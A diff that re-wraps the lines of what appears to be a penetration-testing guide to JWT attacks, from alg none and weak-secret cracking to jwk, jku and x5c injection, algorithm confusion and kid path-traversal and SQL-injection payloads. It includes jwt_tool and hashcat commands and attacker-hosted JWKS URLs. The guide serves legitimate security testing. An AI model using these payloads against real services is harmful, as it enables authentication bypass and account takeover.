@@ -2,7 +2,13 @@
 
 ## Overview
 
-JSON Web Tokens (JWTs) are frequently misimplemented in ways that allow attacker to forge arbitrary tokens without knowing signing key. Attack surface includes: absent signature verification, algorithm confusion, injection of attacker-controlled keys via header parameters (`jwk`, `jku`, `x5c`), filesystem and SQL injection via `kid` header, and weak HMAC secrets susceptible to offline brute force. Single exploitable JWT vulnerability typically yields full authentication bypass or privilege escalation.
+JSON Web Tokens (JWTs) are frequently misimplemented in ways that allow attacker
+to forge arbitrary tokens without knowing signing key. Attack surface includes:
+absent signature verification, algorithm confusion, injection of
+attacker-controlled keys via header parameters (`jwk`, `jku`, `x5c`), filesystem
+and SQL injection via `kid` header, and weak HMAC secrets susceptible to offline
+brute force. Single exploitable JWT vulnerability typically yields full
+authentication bypass or privilege escalation.
 
 ## JWT Structure
 
@@ -33,17 +39,22 @@ JWT consists of three base64url-encoded parts separated by dots:
 }
 ```
 
-**Signature** — HMAC or RSA/ECDSA signature over `base64url(header).base64url(payload)` using server's secret or private key.
+**Signature** — HMAC or RSA/ECDSA signature over
+`base64url(header).base64url(payload)` using server's secret or private key.
 
-Header and payload are base64url-encoded, not encrypted — anyone can decode them. Security depends entirely on signature and secrecy/integrity of signing key.
+Header and payload are base64url-encoded, not encrypted — anyone can decode
+them. Security depends entirely on signature and secrecy/integrity of signing
+key.
 
 ## Tooling
 
 **Caido JWT Analyzer plugin:**
 
 - Adds **JWT Analyzer Keys** tab for managing RSA/symmetric keys
-- Adds **JSON Web Token** sub-tab in Caido Replay for editing and re-signing JWT fields inline
-- Provides one-click **Attack** menu for `jwk` injection, algorithm confusion, and embedded JWK
+- Adds **JSON Web Token** sub-tab in Caido Replay for editing and re-signing JWT
+  fields inline
+- Provides one-click **Attack** menu for `jwk` injection, algorithm confusion,
+  and embedded JWK
 
 **jwt_tool (CLI):**
 
@@ -62,23 +73,29 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 
 - JWT present in `Authorization: Bearer` header, cookies, or query parameters
 - `alg: none` is accepted (test by removing signature)
-- Different error responses for modified signature vs. Modified payload (suggests partial verification)
-- JWKS endpoint (`/.well-known/jwks.json`) is accessible — check whether `jku` in header is followed without domain restriction
+- Different error responses for modified signature vs. Modified payload
+  (suggests partial verification)
+- JWKS endpoint (`/.well-known/jwks.json`) is accessible — check whether `jku`
+  in header is followed without domain restriction
 - `kid` header contains string that resembles filename or database key name
 - application accepts both HS256 and RS256 tokens (algorithm confusion surface)
-- Response contains JWT errors that leak implementation details (e.g., library name and version)
+- Response contains JWT errors that leak implementation details (e.g., library
+  name and version)
 
 ## Attack 1: Accepting Arbitrary Signatures (No Verification)
 
-**Root cause:** Developer uses `decode()` instead of `verify()` (e.g., Node.js `jsonwebtoken` library). Signature is never checked.
+**Root cause:** Developer uses `decode()` instead of `verify()` (e.g., Node.js
+`jsonwebtoken` library). Signature is never checked.
 
 **Steps:**
 
 1. Intercept request with JWT in Caido Replay
-2. In **JSON Web Token** tab, modify payload claims (e.g., change `"sub"` to another username, set `"isAdmin": true`)
+2. In **JSON Web Token** tab, modify payload claims (e.g., change `"sub"` to
+   another username, set `"isAdmin": true`)
 3. Send request without re-signing — server accepts any signature
 
-**Detection:** Modify single payload byte and observe whether server returns 200 or 401. If 200, verification is absent.
+**Detection:** Modify single payload byte and observe whether server returns 200
+or 401. If 200, verification is absent.
 
 ```bash
 # Quick test: corrupt the signature and observe response:
@@ -88,7 +105,8 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 
 ## Attack 2: `alg: none` Bypass
 
-**Root cause:** Server accepts unsigned ("unsecured") JWTs when `alg` is set to `none`.
+**Root cause:** Server accepts unsigned ("unsecured") JWTs when `alg` is set to
+`none`.
 
 **Steps:**
 
@@ -115,7 +133,8 @@ python3 jwt_tool.py <JWT> -X a
 
 ## Attack 3: Brute-Forcing Weak HS256 Secrets
 
-**Root cause:** Application uses guessable or default HMAC secret (HS256/HS384/HS512).
+**Root cause:** Application uses guessable or default HMAC secret
+(HS256/HS384/HS512).
 
 **hashcat command:**
 
@@ -131,12 +150,14 @@ Output format on success:
 
 If running hashcat second time, add `--show` to display cached results.
 
-**Recommended wordlist:** [wallarm/jwt-secrets](https://github.com/wallarm/jwt-secrets/blob/master/jwt.secrets.list)
+**Recommended wordlist:**
+[wallarm/jwt-secrets](https://github.com/wallarm/jwt-secrets/blob/master/jwt.secrets.list)
 
 **After cracking:**
 
 1. Modify payload claims as desired
-2. Re-sign token using recovered secret (Caido JWT Analyzer plugin → edit payload → re-sign with known secret)
+2. Re-sign token using recovered secret (Caido JWT Analyzer plugin → edit
+   payload → re-sign with known secret)
 
 **jwt_tool command:**
 
@@ -146,7 +167,8 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 
 ## Attack 4: `jwk` Header Injection
 
-**Root cause:** Server uses any public key embedded in token's `jwk` header parameter instead of validating against server-side allowlist.
+**Root cause:** Server uses any public key embedded in token's `jwk` header
+parameter instead of validating against server-side allowlist.
 
 **Steps:**
 
@@ -156,7 +178,9 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 4. Click **Attack** → **Embedded JWK** → select your generated RSA key
 5. Send request
 
-**What happens:** attacker's public key is embedded in `jwk` header; token is signed with attacker's private key. Misconfigured server trusts embedded key and verifies successfully.
+**What happens:** attacker's public key is embedded in `jwk` header; token is
+signed with attacker's private key. Misconfigured server trusts embedded key and
+verifies successfully.
 
 **Manual header structure:**
 
@@ -176,7 +200,8 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 
 ## Attack 5: `jku` Header Injection
 
-**Root cause:** Server fetches JWK Set from URL in `jku` header parameter without restricting which domains are allowed.
+**Root cause:** Server fetches JWK Set from URL in `jku` header parameter
+without restricting which domains are allowed.
 
 **Steps:**
 
@@ -204,7 +229,8 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 
 4. Sign token with your RSA private key and send
 
-**Bypass domain allowlist filters** using URL parsing tricks (same techniques as SSRF allowlist bypass):
+**Bypass domain allowlist filters** using URL parsing tricks (same techniques as
+SSRF allowlist bypass):
 
 ```
 https://trusted.example.com@attacker.example.com/jwks.json
@@ -230,7 +256,8 @@ python3 jwt_tool.py <JWT> -X s -ju https://attacker.example.com/jwks.json
 
 ## Attack 6: `kid` Parameter — Path Traversal
 
-**Root cause:** `kid` header value is used to look up key file on disk without sanitization, enabling directory traversal.
+**Root cause:** `kid` header value is used to look up key file on disk without
+sanitization, enabling directory traversal.
 
 **Steps:**
 
@@ -240,10 +267,12 @@ python3 jwt_tool.py <JWT> -X s -ju https://attacker.example.com/jwks.json
     { "kid": "../../dev/null", "alg": "HS256" }
     ```
 
-2. Sign JWT using **empty string** as HMAC secret (`/dev/null` returns empty bytes on read)
+2. Sign JWT using **empty string** as HMAC secret (`/dev/null` returns empty
+   bytes on read)
 3. Send forged token
 
-**Why `/dev/null` works:** It is present on all Linux systems and always returns empty byte string, making signing secret predictable (empty string `""`).
+**Why `/dev/null` works:** It is present on all Linux systems and always returns
+empty byte string, making signing secret predictable (empty string `""`).
 
 **Other traversal targets to test:**
 
@@ -261,7 +290,8 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "../../dev/null" -pc sub -pv administra
 
 ## Attack 7: `kid` Parameter — SQL Injection
 
-**Root cause:** `kid` value is interpolated into SQL query used to retrieve verification key.
+**Root cause:** `kid` value is interpolated into SQL query used to retrieve
+verification key.
 
 **Payload example:**
 
@@ -269,7 +299,8 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "../../dev/null" -pc sub -pv administra
 ' UNION SELECT 'attacker-secret' --
 ```
 
-Set `kid` to SQL injection payload that causes database to return known string, then sign JWT with that known string as HMAC secret:
+Set `kid` to SQL injection payload that causes database to return known string,
+then sign JWT with that known string as HMAC secret:
 
 ```json
 {
@@ -278,7 +309,8 @@ Set `kid` to SQL injection payload that causes database to return known string, 
 }
 ```
 
-Sign token using `attacker-secret` as HMAC key. Server executes injected query, receives `attacker-secret`, and uses it to verify token — which passes.
+Sign token using `attacker-secret` as HMAC key. Server executes injected query,
+receives `attacker-secret`, and uses it to verify token — which passes.
 
 ```bash
 # jwt_tool with custom kid and signing secret:
@@ -287,7 +319,9 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "' UNION SELECT 'mysecret' -- " -S hs25
 
 ## Attack 8: `x5c` Certificate Injection
 
-**Root cause:** Similar to `jwk` injection — server trusts self-signed certificate chain embedded in `x5c` header instead of validating against allowlist.
+**Root cause:** Similar to `jwk` injection — server trusts self-signed
+certificate chain embedded in `x5c` header instead of validating against
+allowlist.
 
 `x5c` header contains base64-encoded X.509 certificate chain. Attacker can:
 
@@ -295,7 +329,9 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "' UNION SELECT 'mysecret' -- " -S hs25
 2. Embed it in `x5c` header
 3. Sign JWT with matching private key
 
-Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors `jwk` injection — use Caido JWT Analyzer plugin's embedded certificate attack option.
+Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors
+`jwk` injection — use Caido JWT Analyzer plugin's embedded certificate attack
+option.
 
 ```json
 {
@@ -308,9 +344,13 @@ Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors `j
 
 ## Attack 9: Algorithm Confusion (RS256 → HS256)
 
-**Root cause:** Server accepts both RS256 and HS256. When it sees `"alg":"HS256"`, it uses its RSA public key as HMAC secret — which attacker can obtain and use to forge tokens.
+**Root cause:** Server accepts both RS256 and HS256. When it sees
+`"alg":"HS256"`, it uses its RSA public key as HMAC secret — which attacker can
+obtain and use to forge tokens.
 
-**Logic:** With HS256, signature is `HMAC(header.payload, secret)`. If server uses its RSA public key as HMAC secret when processing HS256 tokens, and attacker knows public key, attacker can produce valid signature.
+**Logic:** With HS256, signature is `HMAC(header.payload, secret)`. If server
+uses its RSA public key as HMAC secret when processing HS256 tokens, and
+attacker knows public key, attacker can produce valid signature.
 
 **Steps:**
 
@@ -329,8 +369,10 @@ Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors `j
 
 2. **Convert public key to correct format** for use as HMAC secret:
 
-- In Caido JWT Analyzer plugin: import RSA public key → right-click → "Copy Public Key as PEM"
-- Create new Symmetric Key in JWT Analyzer plugin using PEM content as secret value
+- In Caido JWT Analyzer plugin: import RSA public key → right-click → "Copy
+  Public Key as PEM"
+- Create new Symmetric Key in JWT Analyzer plugin using PEM content as secret
+  value
 
 1. **In Caido JWT Analyzer plugin:**
 
@@ -396,7 +438,10 @@ Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsI
 
 ## Validation and Impact Demonstration
 
-**CONFIRM:** For each attack vector, test with modified payload that does not grant privilege (e.g., change `sub` to nonexistent user). If request succeeds, vulnerability is confirmed without triggering unauthorized access during testing.
+**CONFIRM:** For each attack vector, test with modified payload that does not
+grant privilege (e.g., change `sub` to nonexistent user). If request succeeds,
+vulnerability is confirmed without triggering unauthorized access during
+testing.
 
 **EXPLOIT progression:**
 
@@ -404,7 +449,8 @@ Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsI
 2. Select applicable attack vector based on server behavior
 3. Modify payload to add `"isAdmin": true` or change `"sub"` to target account
 4. Forge or re-sign using applicable technique
-5. Submit and observe response — successful exploitation returns data or functionality only available to claimed role/identity
+5. Submit and observe response — successful exploitation returns data or
+   functionality only available to claimed role/identity
 
 **POC structure:**
 
